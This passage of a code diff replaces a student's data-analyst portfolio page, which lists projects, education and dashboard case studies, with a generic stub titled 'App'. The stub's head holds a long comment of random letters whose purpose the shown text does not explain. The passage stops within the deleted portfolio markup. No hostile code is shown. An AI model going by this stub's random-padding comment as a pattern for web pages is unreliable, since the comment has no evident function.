@@ -1,691 +1,134 @@
-<!DOCTYPE html>
-<html lang="en" data-theme="dark">
-
+<!DOCTYPE HTML>
+<html>
 <head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Sasi Kumar | Data Analyst Portfolio</title>
-    <meta name="description" content="Portfolio of Sasi Kumar — Data Analyst skilled in Python, SQL, Power BI, and A/B Testing. Explore projects analyzing 1M+ transactions, $1.7M+ revenue impact, and 295K+ A/B sessions.">
-    <!-- SEO / OpenGraph Tags -->
-    <meta property="og:title" content="Sasi Kumar | Data Analyst Portfolio" />
-    <meta property="og:description" content="Explore my Data Analytics projects including Customer Churn Analysis, E-Commerce Dashboards, and A/B Testing." />
-    <meta property="og:image" content="https://sasikumar-19.github.io/Portfolio/portfolio_demo_1776479610115.webp" />
-    <meta property="og:url" content="https://sasikumar-19.github.io/Portfolio/" />
-    <meta property="og:type" content="website" />
-    
-    <!-- Schema.org JSON-LD -->
-    <script type="application/ld+json">
-    {
-        "@context": "http://schema.org",
-        "@type": "Person",
-        "name": "Sasi Kumar",
-        "jobTitle": "Data Analyst",
-        "description": "Data Analyst skilled in Python, SQL, and Power BI. Experience driving business insights, creating dashboards, and executing A/B tests.",
-        "url": "https://sasikumar-19.github.io/Portfolio/",
-        "sameAs": [
-            "https://github.com/Sasikumar-19",
-            "https://www.linkedin.com/in/sasikumar19"
-        ],
-        "knowsAbout": ["Data Analysis", "SQL", "Python", "Power BI", "A/B Testing", "Machine Learning", "Anomaly Detection"]
-    }
-    </script>
-    <!-- Fonts -->
-    <link rel="preconnect" href="https://fonts.googleapis.com">
-    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
-    <link
-        href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600&family=Outfit:wght@400;700;800&display=swap"
-        rel="stylesheet">
-    <!-- Icons -->
-    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
-    <!-- Favicon -->
-    <link rel="icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'><rect rx='20' width='100' height='100' fill='%236d28d9'/><text x='50' y='68' font-size='50' font-family='Arial' font-weight='bold' fill='white' text-anchor='middle'>SK</text></svg>" type="image/svg+xml">
-    <!-- Styles -->
-    <link rel="stylesheet" href="style.css">
+<meta charset="UTF-8">
+<link rel="icon" href="data:,">
+<!-- dAlseTJbEnSrbtiYXXVGENyJsineYBpmPpOjYwMotWdtEIOdXHzsqreakNrCqIThkChWgLFEVNLBkCudeegneibjBfqvSmsZXRSdTfDmqxfeFYPjmaExFQKGRtaxbsCgYrFUwfWttrRDUcVYHIReSYBfineVKZzARubILTMWLDvVRDrwxRRJaIrhGyXfGwAyZUYmYIXRXNcXGPxunefvrsjIvjnyFsqhOcgYglgHumaFiymxAaAOTgIVsxQkovMtPNCDHrKloMuXXupTkWkEkNdVNnnqDQWNMDeeIQZqFHHHYajznbNdURzAoeGoZgHqPrTBbtPxW -->
+<title>App</title>
 </head>
-
 <body>
-    <!-- Background Animated Particles Canvas -->
-    <canvas id="bg-canvas"></canvas>
-
-    <!-- Navigation -->
-    <nav class="navbar">
-        <div class="logo">
-            <span class="logo-text">Sasi Kumar<span class="dot">.</span></span>
-        </div>
-        <ul class="nav-links">
-            <li><a href="#hero" class="nav-link active">Home</a></li>
-            <li><a href="#about" class="nav-link">About</a></li>
-            <li><a href="#experience" class="nav-link">Experience</a></li>
-            <li><a href="#education" class="nav-link">Education</a></li>
-            <li><a href="#projects" class="nav-link">Projects</a></li>
-            <li><a href="#contact" class="nav-link">Contact</a></li>
-            <li>
-                <button id="theme-toggle" class="theme-btn" aria-label="Toggle Dark/Light Mode">
-                    <i class="fa-solid fa-sun"></i>
-                </button>
-            </li>
-        </ul>
-        <div class="hamburger">
-            <span class="bar"></span>
-            <span class="bar"></span>
-            <span class="bar"></span>
-        </div>
-    </nav>
-
-    <main>
-        <!-- Home / Hero Section -->
-        <section id="hero" class="hero-section hidden-element">
-            <div class="hero-content">
-                <div class="status-pill">
-                    <span class="status-dot"></span> Data Analyst — Open to Opportunities
-                </div>
-                <p class="greeting">Hello, I am</p>
-                <h1 class="main-title">Sasi <span class="gradient-text">Kumar</span></h1>
-                <h2 class="sub-title typing-container">Data Analyst</h2>
-                <p class="hero-desc">
-                    I turn raw data into decisions — through Python, SQL, and dashboards built on real business problems.<br><br>
-                    <strong>Open to Data Analyst internships and 2027 full-time roles. Let's talk.</strong>
-                </p>
-                <div class="hero-buttons">
-                    <a href="#projects" class="btn btn-primary">View Projects</a>
-                    <a href="sasi_resume.pdf" target="_blank" class="btn btn-secondary">Resume <i class="fa-solid fa-download"></i></a>
-                    <a href="#contact" class="btn btn-secondary">Get In Touch</a>
-                </div>
-                <div class="hero-socials">
-                    <a href="https://github.com/Sasikumar-19" target="_blank" rel="noopener" aria-label="GitHub"><i class="fa-brands fa-github"></i></a>
-                    <a href="https://www.linkedin.com/in/sasikumar19" target="_blank" rel="noopener" aria-label="LinkedIn"><i class="fa-brands fa-linkedin"></i></a>
-                    <a href="mailto:anvsasikumar19@gmail.com" aria-label="Email"><i class="fa-solid fa-envelope"></i></a>
-                </div>
-            </div>
-            <div class="hero-visual hidden-element right">
-                <div class="avatar-card glass-panel">
-                    <div class="avatar-glow"></div>
-                    <img src="profile.jpg" alt="Sasi Kumar" class="avatar-img">
-                    <div class="avatar-info">
-                        <h3>Sasi Kumar</h3>
-                        <p>Data Analyst</p>
-                        <span class="badge-education"><i class="fa-solid fa-graduation-cap"></i> B-Tech CSE (CGPA: 8.78)</span>
-                    </div>
-                </div>
-                <div class="stats-grid">
-                    <div class="stat-card glass-panel">
-                        <div class="stat-icon"><i class="fa-solid fa-cash-register"></i></div>
-                        <div class="stat-num">1M+</div>
-                        <div class="stat-label">Transactions Analyzed</div>
-                    </div>
-                    <div class="stat-card glass-panel">
-                        <div class="stat-icon"><i class="fa-solid fa-sack-dollar"></i></div>
-                        <div class="stat-num">$1.7M+</div>
-                        <div class="stat-label">Revenue Impact Modeled</div>
-                    </div>
-                    <div class="stat-card glass-panel">
-                        <div class="stat-icon"><i class="fa-solid fa-flask"></i></div>
-                        <div class="stat-num">295K+</div>
-                        <div class="stat-label">A/B Sessions Tested</div>
-                    </div>
-                    <div class="stat-card glass-panel">
-                        <div class="stat-icon"><i class="fa-solid fa-graduation-cap"></i></div>
-                        <div class="stat-num">8.78</div>
-                        <div class="stat-label">B-Tech CGPA</div>
-                    </div>
-                </div>
-            </div>
-        </section>
-
-        <!-- About & Skills Section -->
-        <section id="about" class="about-section">
-            <div class="section-heading hidden-element">
-                <h2>About <span class="gradient-text">Me</span></h2>
-                <div class="heading-line"></div>
-            </div>
-
-            <div class="about-grid">
-                <div class="about-text hidden-element left">
-                    <h3>My Journey</h3>
-                    <p>I'm Sasi Kumar, a final-year Computer Science student (graduating 2027) who has built 6 end-to-end data analytics projects that go beyond notebooks — ones that end in a business recommendation, an ROI figure, or a dashboard someone can actually use.</p>
-                    <p>My two self-directed projects cover customer churn ($1.7M+ revenue impact quantified with a 300%+ ROI retention model) and pricing optimisation (1M+ retail transactions, per-category elasticity model, A/B validated discount tiers). Both projects started with a business question — not a dataset — and ended with a recommendation a CFO or retention manager could act on.</p>
-                    <p>I'm strongest at the intersection of SQL, Python analysis, and business storytelling. I want to work somewhere that treats data as a decision-making tool, not just a reporting function.</p>
-                    <div style="margin-top: 2rem;">
-                        <h4 style="color: var(--accent-3); margin-bottom:10px;">Certifications</h4>
-                        <ul>
-                            <li><i class="fa-solid fa-certificate"></i> Deloitte Data Analyst Job Simulation</li>
-                            <li><i class="fa-solid fa-certificate"></i> Oracle Certified Associate – MySQL Heatwave</li>
-                            <li><i class="fa-solid fa-certificate"></i> Aviatrix Certified Engineer – Multicloud Network (Foundation for cloud data pipelines)</li>
-                        </ul>
-                    </div>
-                </div>
-
-                <div class="skills-container hidden-element right">
-                    <h3>Technical Skills</h3>
-                    <div class="skills-category">
-                        <h4 style="color: var(--accent-3); margin: 15px 0 10px 0; font-weight: 500; font-size: 0.9rem; text-transform: uppercase; letter-spacing: 1px;">Core Languages</h4>
-                        <div class="skills-grid">
-                            <div class="skill-tag"><i class="fa-brands fa-python"></i> Python</div>
-                            <div class="skill-tag"><i class="fa-solid fa-database"></i> SQL</div>
-                        </div>
-                    </div>
-                    
-                    <div class="skills-category">
-                        <h4 style="color: var(--accent-3); margin: 15px 0 10px 0; font-weight: 500; font-size: 0.9rem; text-transform: uppercase; letter-spacing: 1px;">Libraries</h4>
-                        <div class="skills-grid">
-                            <div class="skill-tag"><i class="fa-solid fa-table"></i> Pandas</div>
-                            <div class="skill-tag"><i class="fa-solid fa-calculator"></i> NumPy</div>
-                            <div class="skill-tag"><i class="fa-solid fa-chart-line"></i> Matplotlib</div>
-                            <div class="skill-tag"><i class="fa-solid fa-water"></i> Seaborn</div>
-                            <div class="skill-tag"><i class="fa-solid fa-chart-area"></i> Plotly</div>
-                        </div>
-                    </div>
-
-                    <div class="skills-category">
-                        <h4 style="color: var(--accent-3); margin: 15px 0 10px 0; font-weight: 500; font-size: 0.9rem; text-transform: uppercase; letter-spacing: 1px;">Tools</h4>
-                        <div class="skills-grid">
-                            <div class="skill-tag"><i class="fa-solid fa-chart-pie"></i> Power BI</div>
-                            <div class="skill-tag"><i class="fa-brands fa-git-alt"></i> Git</div>
-                            <div class="skill-tag"><i class="fa-solid fa-file-excel"></i> Excel</div>
-                        </div>
-                    </div>
-
-                    <div class="skills-category">
-                        <h4 style="color: var(--accent-3); margin: 15px 0 10px 0; font-weight: 500; font-size: 0.9rem; text-transform: uppercase; letter-spacing: 1px;">Methods</h4>
-                        <div class="skills-grid">
-                            <div class="skill-tag"><i class="fa-solid fa-magnifying-glass-chart"></i> EDA</div>
-                            <div class="skill-tag"><i class="fa-solid fa-vial"></i> A/B Testing</div>
-                            <div class="skill-tag"><i class="fa-solid fa-square-poll-vertical"></i> Statistical Analysis</div>
-                        </div>
-                    </div>
-                </div>
-            </div>
-        </section>
-
-        <!-- Experience Section -->
-        <section id="experience" class="education-section">
-            <div class="section-heading hidden-element">
-                <h2>My <span class="gradient-text">Experience</span></h2>
-                <div class="heading-line"></div>
-            </div>
-            
-            <div class="timeline-container">
-                <!-- Data Analytics Intern -->
-                <div class="timeline-item hidden-element left">
-                    <div class="timeline-icon">
-                        <i class="fa-solid fa-briefcase"></i>
-                    </div>
-                    <div class="timeline-content">
-                        <div class="edu-header">
-                            <div class="edu-title-group">
-                                <h3>Data Analytics Intern</h3>
-                                <div class="edu-school">ApexPlanet Software Pvt. Ltd.</div>
-                            </div>
-                            <div class="edu-date">Feb 2026 &ndash; Apr 2026</div>
-                        </div>
-                        <div class="edu-contributions">
-                            <ul>
-                                <li><i class="fa-solid fa-circle-check"></i> Analyzed 100K+ e-commerce orders across 7 relational datasets, identifying that delivery delays &gt;7 days correlated with a measurable drop in customer review scores &mdash; insight used to redesign the logistics KPI dashboard.</li>
-                                <li><i class="fa-solid fa-circle-check"></i> Built a statistical A/B testing framework on 295K+ landing page sessions using Frequentist Z-tests and Bayesian inference, quantifying that the new page had only a 68.2% probability of outperforming the control (p=0.6338) &mdash; recommended against rollout.</li>
-                                <li><i class="fa-solid fa-circle-check"></i> Developed 3 interactive Power BI dashboards covering retail sales trends, pricing elasticity, and customer churn, each with drill-through filters and DAX-driven KPIs used for stakeholder presentations.</li>
-                            </ul>
-                        </div>
-                    </div>
-                </div>
-            </div>
-        </section>
-
-        <!-- Education Section -->
-        <section id="education" class="education-section">
-            <div class="section-heading hidden-element">
-                <h2>My <span class="gradient-text">Education</span></h2>
-                <div class="heading-line"></div>
-            </div>
-            
-            <div class="timeline-container">
-                <!-- B.Tech -->
-                <div class="timeline-item hidden-element left">
-                    <div class="timeline-icon">
-                        <i class="fa-solid fa-graduation-cap"></i>
-                    </div>
-                    <div class="timeline-content">
-                        <div class="edu-header">
-                            <div class="edu-title-group">
-                                <h3>B-Tech CSE &ndash; CyberSecurity</h3>
-                                <div class="edu-school">Vignan&rsquo;s Institute of Information Technology</div>
-                            </div>
-                            <div class="edu-date">2023 &ndash; 2027</div>
-                        </div>
-                        <div class="edu-contributions">
-                            <ul>
-                                <li><i class="fa-solid fa-circle-check"></i> Maintaining a strong academic standing with a current CGPA of 8.78.</li>
-                            </ul>
-                        </div>
-                    </div>
-                </div>
-
-                <!-- Intermediate -->
-                <div class="timeline-item hidden-element left" style="transition-delay: 100ms;">
-                    <div class="timeline-icon">
-                        <i class="fa-solid fa-graduation-cap"></i>
-                    </div>
-                    <div class="timeline-content">
-                        <div class="edu-header">
-                            <div class="edu-title-group">
-                                <h3>Intermediate</h3>
-                                <div class="edu-school">S.R. Junior College</div>
-                            </div>
-                            <div class="edu-date">2021 &ndash; 2023</div>
-                        </div>
-                        <div class="edu-contributions">
-                            <ul>
-                                <li><i class="fa-solid fa-circle-check"></i> Completed with a percentage of 94.6%.</li>
-                            </ul>
-                        </div>
-                    </div>
-                </div>
-
-                <!-- X Class -->
-                <div class="timeline-item hidden-element left" style="transition-delay: 200ms;">
-                    <div class="timeline-icon">
-                        <i class="fa-solid fa-graduation-cap"></i>
-                    </div>
-                    <div class="timeline-content">
-                        <div class="edu-header">
-                            <div class="edu-title-group">
-                                <h3>X Class</h3>
-                                <div class="edu-school">Ravindra Bharathi School</div>
-                            </div>
-                            <div class="edu-date">2020 &ndash; 2021</div>
-                        </div>
-                        <div class="edu-contributions">
-                            <ul>
-                                <li><i class="fa-solid fa-circle-check"></i> Completed with a perfect percentage of 100%.</li>
-                            </ul>
-                        </div>
-                    </div>
-                </div>
-            </div>
-        </section>
-
-        <!-- Projects Section -->
-        <section id="projects" class="projects-section">
-            <div class="section-heading hidden-element">
-                <h2>Featured <span class="gradient-text">Projects</span></h2>
-                <div class="heading-line"></div>
-            </div>
-            
-            <div class="project-tabs-wrapper hidden-element">
-                <button class="project-tab-btn active" data-filter="all">All Projects</button>
-                <button class="project-tab-btn" data-filter="bi">Dashboards & BI</button>
-                <button class="project-tab-btn" data-filter="stats">Data Science & Stats</button>
-            </div>
-
-            <div class="projects-grid">
-                <!-- Project 1: Customer Churn -->
-                <div class="project-card glass-panel hidden-element up" data-category="bi">
-                    <div class="project-card-badge">Power BI & Modeling</div>
-                    <h3 class="project-card-heading"><i class="fa-solid fa-users-slash"></i> Customer Churn Analysis & Revenue Impact Simulator</h3>
-                    <p class="project-card-text">
-                        Identified $1.7M+ in annual revenue lost and ~1,300 high-risk customers with $23K+/month recoverable (simulated on Kaggle telecom dataset). Built a SQL risk scoring model and Power BI dashboard with a 300%+ ROI retention recommendation.
-                    </p>
-                    <div class="project-tech-tags">
-                        <span class="tech-tag">Python</span>
-                        <span class="tech-tag">SQL</span>
-                        <span class="tech-tag">Power BI</span>
-                        <span class="tech-tag">Risk Scoring</span>
-                    </div>
-                    <div class="project-card-actions">
-                        <button class="btn-primary-sm switch-case-btn" data-target="case-study-churn">
-                            <i class="fa-solid fa-play"></i> Open Live Demo
-                        </button>
-                        <a href="https://customer-churn-analysis-929.streamlit.app/" target="_blank" rel="noopener" class="btn-github-action">
-                            <i class="fa-solid fa-arrow-up-right-from-square"></i> Full App
-                        </a>
-                        <a href="https://github.com/Sasikumar-19/Customer_Churn_Analysis_Revnue_Impact_Simulator" target="_blank" rel="noopener" class="btn-github-action">
-                            <i class="fa-brands fa-github"></i> GitHub Repo
-                        </a>
-                    </div>
-                </div>
-
-                <!-- Project 2: Personal Finance Audit -->
-                <div class="project-card glass-panel hidden-element up" data-category="stats bi" style="transition-delay: 100ms;">
-                    <div class="project-card-badge">ML &amp; Finance</div>
-                    <h3 class="project-card-heading"><i class="fa-solid fa-wallet"></i> Personal Finance Anomaly &amp; Lifestyle Audit</h3>
-                    <p class="project-card-text">
-                        Built an end-to-end ML-powered Streamlit app that analyses bank and UPI statements — IsolationForest flags the top 5% unusual transactions, K-Means clusters monthly spending into Saver/Balanced/High Spender personas, and a savings engine delivers personalised ₹-denominated recommendations.
-                    </p>
-                    <div class="project-tech-tags">
-                        <span class="tech-tag">Python</span>
-                        <span class="tech-tag">Streamlit</span>
-                        <span class="tech-tag">IsolationForest</span>
-                        <span class="tech-tag">K-Means</span>
-                        <span class="tech-tag">Plotly</span>
-                    </div>
-                    <div class="project-card-actions">
-                        <button class="btn-primary-sm switch-case-btn" data-target="case-study-finance">
-                            <i class="fa-solid fa-play"></i> Open Live Demo
-                        </button>
-                        <a href="https://finance-audit.streamlit.app/" target="_blank" rel="noopener" class="btn-github-action">
-                            <i class="fa-solid fa-arrow-up-right-from-square"></i> Full App
-                        </a>
-                        <a href="https://github.com/Sasikumar-19/Personal_Finance_Audit" target="_blank" rel="noopener" class="btn-github-action">
-                            <i class="fa-brands fa-github"></i> GitHub Repo
-                        </a>
-                    </div>
-                </div>
-
-                <!-- Project 3: Pricing Optimization -->
-                <div class="project-card glass-panel hidden-element up" data-category="stats" style="transition-delay: 200ms;">
-                    <div class="project-card-badge">A/B Testing & Stats</div>
-                    <h3 class="project-card-heading"><i class="fa-solid fa-tags"></i> Pricing & Discount Optimization Analysis</h3>
-                    <p class="project-card-text">
-                        Found that margins turn negative beyond a 2.8% discount threshold across 1M+ retail transactions. Modelled price elasticity across 322 categories and A/B validated optimal discount tiers (p&lt;0.001).
-                    </p>
-                    <div class="project-tech-tags">
-                        <span class="tech-tag">Python</span>
-                        <span class="tech-tag">pandas</span>
-                        <span class="tech-tag">scipy.stats</span>
-                        <span class="tech-tag">Power BI</span>
-                    </div>
-                    <div class="project-card-actions">
-                        <a href="https://github.com/Sasikumar-19/Pricing-Discount-Optimization-Analysis" target="_blank" rel="noopener" class="btn-github-action">
-                            <i class="fa-brands fa-github"></i> GitHub Repo
-                        </a>
-                    </div>
-                </div>
-
-                <!-- Project 4: E-Commerce -->
-                <div class="project-card glass-panel hidden-element up" data-category="bi" style="transition-delay: 200ms;">
-                    <div class="project-card-badge">Power BI & EDA</div>
-                    <h3 class="project-card-heading"><i class="fa-solid fa-chart-column"></i> Olist E-Commerce Dashboards</h3>
-                    <p class="project-card-text">
-                        Merged 7 relational datasets covering 100K+ orders to track revenue, delivery performance, and satisfaction KPIs. Found delivery delays beyond 7 days correlated with a measurable drop in review scores.
-                    </p>
-                    <div class="project-tech-tags">
-                        <span class="tech-tag">Python</span>
-                        <span class="tech-tag">Power BI</span>
-                        <span class="tech-tag">Multi-table SQL</span>
-                        <span class="tech-tag">KPI Design</span>
-                    </div>
-                    <div class="project-card-actions">
-                        <a href="https://github.com/Sasikumar-19/Olist-Ecommerce-Dashboard" target="_blank" rel="noopener" class="btn-github-action">
-                            <i class="fa-brands fa-github"></i> GitHub Repo
-                        </a>
-                    </div>
-                </div>
-
-                <!-- Project 5: Walmart EDA -->
-                <div class="project-card glass-panel hidden-element up" data-category="bi stats" style="transition-delay: 300ms;">
-                    <div class="project-card-badge">Machine Learning</div>
-                    <h3 class="project-card-heading"><i class="fa-solid fa-cart-shopping"></i> Walmart Sales EDA & ML Forecasting</h3>
-                    <p class="project-card-text">
-                        Upgraded analysis of 45 stores and $6.7B in revenue using PostgreSQL and Plotly. Engineered time-series features to train and compare ML sales forecasting models, finding Gradient Boosting outperformed economic indicators.
-                    </p>
-                    <div class="project-tech-tags">
-                        <span class="tech-tag">Python</span>
-                        <span class="tech-tag">PostgreSQL</span>
-                        <span class="tech-tag">Plotly</span>
-                        <span class="tech-tag">Time-Series</span>
-                    </div>
-                    <div class="project-card-actions">
-                        <a href="https://github.com/Sasikumar-19/Walmart-Sales-EDA" target="_blank" rel="noopener" class="btn-github-action">
-                            <i class="fa-brands fa-github"></i> GitHub Repo
-                        </a>
-                    </div>
-                </div>
-
-                <!-- Project 6: A/B Testing -->
-                <div class="project-card glass-panel hidden-element up" data-category="stats" style="transition-delay: 400ms;">
-                    <div class="project-card-badge">Stats & Inference</div>
-                    <h3 class="project-card-heading"><i class="fa-solid fa-flask-vial"></i> A/B Testing Framework (Frequentist & Bayesian)</h3>
-                    <p class="project-card-text">
-                        Built a complete experimentation framework testing 295K+ sessions. Conducted pre-test power analysis, followed by Frequentist Z-tests and Bayesian inference, proving the new page had only a 68.2% probability of outperforming the control.
-                    </p>
-                    <div class="project-tech-tags">
-                        <span class="tech-tag">Python</span>
-                        <span class="tech-tag">Bayesian</span>
-                        <span class="tech-tag">Frequentist</span>
-                        <span class="tech-tag">Power Analysis</span>
-                    </div>
-                    <div class="project-card-actions">
-                        <a href="https://github.com/Sasikumar-19/AB-Testing-Landing-Page" target="_blank" rel="noopener" class="btn-github-action">
-                            <i class="fa-brands fa-github"></i> GitHub Repo
-                        </a>
-                    </div>
-                </div>
-            </div>
-
-      <!-- ═══ INTERACTIVE CASE STUDIES ═══ -->
-      <div class="featured-case-study-container">
-
-        <!-- Case Study: Personal Finance Audit -->
-        <div class="case-study-block hidden" id="case-study-finance">
-          <div class="case-study-header glass-panel">
-            <div>
-              <h3 class="case-study-title"><i class="fa-solid fa-wallet"></i> Case Study: Personal Finance Anomaly &amp; Lifestyle Audit</h3>
-              <p class="case-study-sub">IsolationForest Anomaly Detection · K-Means Persona Clustering · Savings Engine</p>
-            </div>
-            <a href="https://github.com/Sasikumar-19/Personal_Finance_Audit" target="_blank" rel="noopener" class="btn-github-action"><i class="fa-brands fa-github"></i> Full Repository</a>
-          </div>
-
-          <div class="slicers-bar glass-panel">
-            <div class="slicers-header"><i class="fa-solid fa-sliders"></i> <strong>Dynamic Scenario &amp; Filters:</strong> <span class="slicer-tip">Select sample dataset or adjust filters</span></div>
-            <div class="slicers-grid">
-              <div class="slicer-group">
-                <label for="fin-preset-scenario"><i class="fa-solid fa-chart-pie"></i> Sample Profile:</label>
-                <select id="fin-preset-scenario" class="custom-select">
-                  <option value="standard">📊 Standard Audit (6 Months)</option>
-                  <option value="high-spender">🔴 High Spender Scenario</option>
-                  <option value="saver">🟢 Frugal Saver Scenario</option>
-                </select>
-              </div>
-              <div class="slicer-group">
-                <label for="fin-filter-month"><i class="fa-regular fa-calendar"></i> Month:</label>
-                <select id="fin-filter-month" class="custom-select">
-                  <option value="all">All Months</option>
-                </select>
-              </div>
-              <div class="slicer-group">
-                <label for="fin-filter-category"><i class="fa-solid fa-tags"></i> Category:</label>
-                <select id="fin-filter-category" class="custom-select">
-                  <option value="all">All Categories</option>
-                </select>
-              </div>
-              <div class="slicer-group">
-                <label for="fin-filter-anomaly"><i class="fa-solid fa-triangle-exclamation"></i> Show:</label>
-                <select id="fin-filter-anomaly" class="custom-select">
-                  <option value="all">All Transactions</option>
-                  <option value="anomaly">🚨 Anomalies Only</option>
-                  <option value="normal">Normal Only</option>
-                </select>
-              </div>
-            </div>
-          </div>
-
-          <div class="kpi-row">
-            <div class="kpi-card"><span class="kpi-title">Total Spend</span><span class="kpi-value" id="fin-kpi-total">₹0</span><span class="kpi-sub">Filtered Period</span></div>
-            <div class="kpi-card"><span class="kpi-title">Avg Monthly</span><span class="kpi-value" id="fin-kpi-avg">₹0</span><span class="kpi-sub">6-Month Average</span></div>
-            <div class="kpi-card"><span class="kpi-title">Anomalies Detected</span><span class="kpi-value" id="fin-kpi-anomalies">0</span><span class="kpi-sub">IsolationForest (5%)</span></div>
-            <div class="kpi-card"><span class="kpi-title">Savings Potential</span><span class="kpi-value" id="fin-kpi-savings">₹0</span><span class="kpi-sub">~12% Optimisation</span></div>
-          </div>
-
-          <div class="charts-row">
-            <div class="chart-box glass-panel"><h4>Spending by Category</h4><div class="chart-canvas-wrap"><canvas id="fin-donut-chart"></canvas></div></div>
-            <div class="chart-box glass-panel"><h4>Monthly Trend (Normal vs Anomaly)</h4><div class="chart-canvas-wrap"><canvas id="fin-trend-chart"></canvas></div></div>
-          </div>
-
-          <div class="dashboard-section glass-panel">
-            <h4><i class="fa-solid fa-brain"></i> K-Means Spending Personas</h4>
-            <p style="color:var(--text-secondary);margin-bottom:1rem;">Each month clustered into a spending persona based on category-level spend patterns.</p>
-            <div class="persona-grid" id="fin-persona-cards"></div>
-          </div>
-
-          <div class="dashboard-section glass-panel">
-            <h4><i class="fa-solid fa-triangle-exclamation"></i> Flagged Anomalous Transactions</h4>
-            <div class="table-responsive">
-              <table class="sql-table">
-                <thead><tr><th>Date</th><th>Amount</th><th>Category</th><th>Description</th><th>Status</th></tr></thead>
-                <tbody id="fin-anomaly-tbody"></tbody>
-              </table>
-            </div>
-          </div>
-
-          <div class="dashboard-section glass-panel">
-            <h4><i class="fa-solid fa-lightbulb"></i> Personalised Savings Recommendations</h4>
-            <div class="savings-tips" id="fin-savings-tips">
-              <div class="savings-tip tip-high"><span class="tip-badge">🔴 High</span><strong>Food &amp; Dining</strong> — 18.2% of total spend. A 10% cut saves ₹2,780/year. Try cooking 3x/week.</div>
-              <div class="savings-tip tip-high"><span class="tip-badge">🔴 High</span><strong>Monthly Budget</strong> — 2 High Spender months detected (May, Mar). Set a spending alert at ₹34,775/month.</div>
-              <div class="savings-tip tip-medium"><span class="tip-badge">🟡 Medium</span><strong>Subscriptions</strong> — ₹524/month on entertainment. Audit subscriptions — save ₹157/month.</div>
-              <div class="savings-tip tip-opportunity"><span class="tip-badge">🟢 Opportunity</span><strong>Savings Potential</strong> — Matching Saver months year-round saves ₹1,15,500/year.</div>
-            </div>
-          </div>
-        </div>
-
-        <!-- Case Study: Customer Churn Analysis -->
-        <div class="case-study-block hidden" id="case-study-churn">
-          <div class="case-study-header glass-panel">
-            <div>
-              <h3 class="case-study-title"><i class="fa-solid fa-users-slash"></i> Case Study: Customer Churn &amp; Revenue Impact Simulator</h3>
-              <p class="case-study-sub">SQL Risk Scoring · Power BI Dashboard · ROI Retention Model (7,043 customers)</p>
-            </div>
-            <a href="https://github.com/Sasikumar-19/Customer_Churn_Analysis_Revnue_Impact_Simulator" target="_blank" rel="noopener" class="btn-github-action"><i class="fa-brands fa-github"></i> Full Repository</a>
-          </div>
-
-          <div class="slicers-bar glass-panel">
-            <div class="slicers-row">
-              <div class="slicers-main">
-                <div class="slicers-header"><i class="fa-solid fa-sliders"></i> <strong>Dashboard Filters:</strong></div>
-                <div class="slicers-grid">
-                  <div class="slicer-group">
-                    <label for="churn-filter-contract"><i class="fa-solid fa-file-contract"></i> Contract:</label>
-                    <select id="churn-filter-contract" class="custom-select">
-                      <option value="all">All Contracts</option>
-                      <option value="Month-to-month">Month-to-month</option>
-                      <option value="One year">One year</option>
-                      <option value="Two year">Two year</option>
-                    </select>
-                  </div>
-                  <div class="slicer-group">
-                    <label for="churn-filter-tier"><i class="fa-solid fa-shield-halved"></i> Risk Tier:</label>
-                    <select id="churn-filter-tier" class="custom-select">
-                      <option value="all">All Tiers</option>
-                      <option value="High Risk">🔴 High Risk</option>
-                      <option value="Medium Risk">🟡 Medium Risk</option>
-                      <option value="Low Risk">🟢 Low Risk</option>
-                    </select>
-                  </div>
-                </div>
-              </div>
-              <div class="churn-note">
-                <div class="churn-note-icon"><i class="fa-solid fa-circle-info"></i></div>
-                <div>
-                  <strong>What is Churn?</strong>
-                  <p>Customer churn is when a paying customer stops using a service. A 26.5% churn rate means ~1 in 4 customers left, representing $1.7M+ in lost annual revenue. This dashboard analyses why they leave and how to retain them.</p>
-                </div>
-              </div>
-            </div>
-          </div>
-
-          <div class="kpi-row">
-            <div class="kpi-card kpi-red"><span class="kpi-title">Churn Rate</span><span class="kpi-value" id="churn-kpi-rate">26.5%</span><span class="kpi-sub">1,869 of 7,043 lost</span></div>
-            <div class="kpi-card kpi-amber"><span class="kpi-title">Annual Revenue Lost</span><span class="kpi-value" id="churn-kpi-rev">$1,669,570</span><span class="kpi-sub">Churned × Avg Monthly × 12</span></div>
-            <div class="kpi-card kpi-blue"><span class="kpi-title">High Risk Active</span><span class="kpi-value" id="churn-kpi-highrisk">296</span><span class="kpi-sub">Saveable Customers</span></div>
-            <div class="kpi-card kpi-green"><span class="kpi-title">Recoverable</span><span class="kpi-value" id="churn-kpi-recover">$23,386/mo</span><span class="kpi-sub">Monthly Revenue</span></div>
-          </div>
-
-          <div class="charts-row">
-            <div class="chart-box glass-panel"><h4>Risk Tier Distribution</h4><div class="chart-canvas-wrap"><canvas id="churn-donut-chart"></canvas></div></div>
-            <div class="chart-box glass-panel"><h4>Churn Rate by Contract Type</h4><div class="chart-canvas-wrap"><canvas id="churn-contract-chart"></canvas></div></div>
-          </div>
-
-          <div class="charts-row">
-            <div class="chart-box chart-box-full glass-panel"><h4>Churn Rate vs Tenure (Early Churn Cliff)</h4><div class="chart-canvas-wrap"><canvas id="churn-tenure-chart"></canvas></div></div>
-          </div>
-
-          <div class="dashboard-section glass-panel">
-            <h4><i class="fa-solid fa-table"></i> Top High-Risk Active Customers (Score 9/10)</h4>
-            <div class="table-responsive">
-              <table class="sql-table">
-                <thead><tr><th>Customer ID</th><th>Contract</th><th>Tenure</th><th>Monthly $</th><th>Internet</th><th>Risk Score</th><th>Status</th></tr></thead>
-                <tbody id="churn-risk-tbody"></tbody>
-              </table>
-            </div>
-          </div>
-
-          <div class="dashboard-section glass-panel">
-            <h4><i class="fa-solid fa-calculator"></i> ROI Retention Simulator</h4>
-            <p style="color:var(--text-secondary);margin-bottom:1.5rem;">Adjust levers to model the return on a customer retention intervention targeting 296 high-risk active customers.</p>
-            <div class="roi-sliders">
-              <div class="roi-slider-group">
-                <label>Retention Success Rate: <strong id="churn-ret-val">30%</strong></label>
-                <input type="range" id="churn-retention-rate" min="5" max="80" value="30" step="5">
-              </div>
-              <div class="roi-slider-group">
-                <label>Cost per Customer: <strong id="churn-cost-val">$10</strong></label>
-                <input type="range" id="churn-cost-per-cust" min="0" max="100" value="10" step="5">
